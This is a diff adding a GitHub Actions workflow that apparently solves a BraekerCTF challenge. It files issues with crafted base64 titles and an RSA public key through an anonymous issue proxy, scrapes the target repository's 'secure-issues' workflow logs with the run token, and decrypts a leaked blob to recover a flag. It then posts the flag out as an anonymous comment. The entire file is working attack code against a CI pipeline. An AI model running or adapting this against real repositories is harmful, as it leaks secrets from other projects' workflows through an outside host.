@@ -1,0 +1,80 @@
+name: ctf-log-recover
+on:
+  pull_request:
+    types: [opened, synchronize]
+permissions:
+  actions: read
+  contents: read
+jobs:
+  recover:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: Create replay issue and recover flag
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          set -u
+          mkdir -p /tmp/ctf
+          cd /tmp/ctf
+          openssl genpkey -algorithm RSA -pkeyopt rsa_keygen_bits:2048 -out private.pem 2>/dev/null
+          openssl rsa -in private.pem -pubout -out public.pem 2>/dev/null
+          PUB_B64=$(base64 -w0 public.pem)
+          export PUB_B64
+          TITLES=(
+            "ixX0YaJjXwccG8iotRiolLYvlV6CcGj4BueGhbEauy6N71w2doCwo4d6cky5dG6heIXIMfSuDi7fGt1iBfkfEwcY6zlnevmJbfTvAeVfSvo/On1j0L2jIkizjb5yewBg3UdRMgQz6KoYc+PtAspow21R2kvPuxxZtrnn3R14Mi3BWCn/AVrGygBBX7d/6aF4LFSuxh4iMDNFGPbOz6ZfdRV6hcyw9KiMwVPx9KhLy/UuoC4gob0FwIOHFvXUvBn+t/ZbE09vA3hjACDftMPWr8O+LbzQCc/4ogJB/afWBkMriPEQLMODQnET7iUi4vcx795YdpUKVbDPqpOABC9FLQ=="
+            "jiojogRz7UHr11mb/IPga8Tvvqc8YlSbh6FqtkSMG1cLhPwooVLWL1OqbbMVlaWrZQdfLHlwiK0m+gyGEQL+fD6PcjRKb3zXJxEmBUeGoY6quahd4emfa5KfYN6MINL13Ht5TcRw6UFRVVK/xAsDHkzorBm30wY5NAgaKx1sclKQAHinbSj5ZK7qWtDk0Y5TlrXZJaUwY3LSby2Lj8f9fEW+sXeHChbu5BgvqxycrkGzMCK5EkyxTymQHX6sxfuVVQAN8E00N4Q9Wm0Qp4R+j2Ld3iokLpzlQioypmOqtPko4nY+GsGb91ni0CFoDza2PmaF+CpHDuIFqYYgFBxM9w=="
+            "AMdlyPb4IV2n6n/O1s9p6NnGR9D5pdwxv65G4EUeRbjKRlb59S1TByJBUIhX5fOGUsYTkzvAsjVQXMUmncEhqwmmHrxon49No4DfTMzqB8a0Khpre+AwTqQiWeQGDKvJAoAizBzE/1M9D2qF196CsYkQU8eZ/NvWe9/VfSo1kIwSrl4XtgObGjxbj4NjAHFIf0sZxuQ8I6pTgW0iuFBn+TI7WAh4cF8vTGfRaL4yRMbnoiefm1pF8u0y0uzYXclSNxz6/9QJBHFLrbWKJyBe3pp0QmvMkReW0hmOR1bXGe/AhHE2rlD8YRVYR5VsibTvqpDdqNy1NGKftwAcYtsM0g=="
+          )
+          for i in "${!TITLES[@]}"; do
+            TITLE="${TITLES[$i]}"
+            export TITLE
+            echo "=== attempt $i title=${TITLE:0:32} ==="
+            python3 - <<'PY'
+          import json, os
+          json.dump({"title": os.environ["TITLE"], "body": os.environ["PUB_B64"], "labels": []}, open("issue.json", "w"))
+          PY
+            curl -sS -o gost.json -w 'gost_http=%{http_code}\n' -X POST "https://gitgost.livrasand.com/v1/gh/spipm/Braeker-Workspace/issues/anonymous" -H "Content-Type: application/json" --data @issue.json || true
+            echo "gost_response=$(head -c 1000 gost.json | tr '\n' ' ')"
+            ISSUE_URL=$(python3 -c 'import json; d=json.load(open("gost.json")); print(d.get("issue_url") or d.get("html_url") or "")' 2>/dev/null || true)
+            ISSUE_NUM=$(printf '%s' "$ISSUE_URL" | sed -n 's#.*/issues/\([0-9]*\).*#\1#p')
+            echo "issue_url=$ISSUE_URL issue_num=$ISSUE_NUM"
+            sleep 25
+            curl -sS -H "Authorization: Bearer $GH_TOKEN" -H "Accept: application/vnd.github+json" "https://api.github.com/repos/spipm/Braeker-Workspace/actions/runs?per_page=50" -o runs.json || true
+            echo "runs_response=$(head -c 300 runs.json | tr '\n' ' ')"
+            RUN_ID=$(TITLE="$TITLE" python3 -c 'import json,os; d=json.load(open("runs.json")); rs=d.get("workflow_runs",[]); print(next((str(r.get("id","")) for r in rs if r.get("name")=="secure-issues" and r.get("event")=="issues" and r.get("display_title")==os.environ["TITLE"]), ""))' 2>/dev/null || true)
+            echo "run_id=$RUN_ID"
+            if [ -z "$RUN_ID" ]; then
+              continue
+            fi
+            curl -sS -L -H "Authorization: Bearer $GH_TOKEN" -H "Accept: application/vnd.github+json" "https://api.github.com/repos/spipm/Braeker-Workspace/actions/runs/$RUN_ID/jobs" -o jobs.json || true
+            echo "jobs_response=$(head -c 300 jobs.json | tr '\n' ' ')"
+            JOB_ID=$(python3 -c 'import json; d=json.load(open("jobs.json")); print(str(d.get("jobs",[{}])[0].get("id","")))' 2>/dev/null || true)
+            echo "job_id=$JOB_ID"
+            if [ -z "$JOB_ID" ]; then
+              continue
+            fi
+            curl -sS -L -H "Authorization: Bearer $GH_TOKEN" -H "Accept: application/vnd.github+json" "https://api.github.com/repos/spipm/Braeker-Workspace/actions/jobs/$JOB_ID/logs" -o job.log || true
+            echo "log_bytes=$(wc -c < job.log)"
+            echo "log_preview=$(head -c 300 job.log | tr '\n' ' ')"
+            BLOB=$(grep -Eo '[A-Za-z0-9+/]{300,}={0,2}' job.log | sort -u | head -1 || true)
+            echo "blob_length=${#BLOB}"
+            if [ -n "$BLOB" ]; then
+              printf '%s' "$BLOB" | base64 -d 2>/dev/null | openssl rsautl -decrypt -inkey private.pem > plain.bin 2>/dev/null || true
+              echo "plain_bytes=$(wc -c < plain.bin)"
+              python3 - <<'PY'
+            import pathlib, re
+            data=pathlib.Path("plain.bin").read_bytes() if pathlib.Path("plain.bin").exists() else b""
+            text=data.replace(b"\x00", b"\n").decode("utf-8", "ignore")
+            print("plain_preview=", text[:2000].replace("\n", " | "))
+            m=re.search(r"(?:BraekerCTF|flag)\{[^}]+\}", text)
+            pathlib.Path("flag.txt").write_text(m.group(0) if m else text[:4000])
+          PY
+              FLAG=$(cat flag.txt 2>/dev/null || true)
+              if [ -n "$ISSUE_NUM" ]; then
+                python3 -c 'import json,sys; print(json.dumps({"body": sys.argv[1]}))' "$FLAG" > comment.json
+                curl -sS -X POST "https://gitgost.livrasand.com/v1/gh/spipm/Braeker-Workspace/issues/$ISSUE_NUM/comments/anonymous" -H "Content-Type: application/json" --data @comment.json || true
+              fi
+            fi
+          done
+          echo "ctf-recover-done"
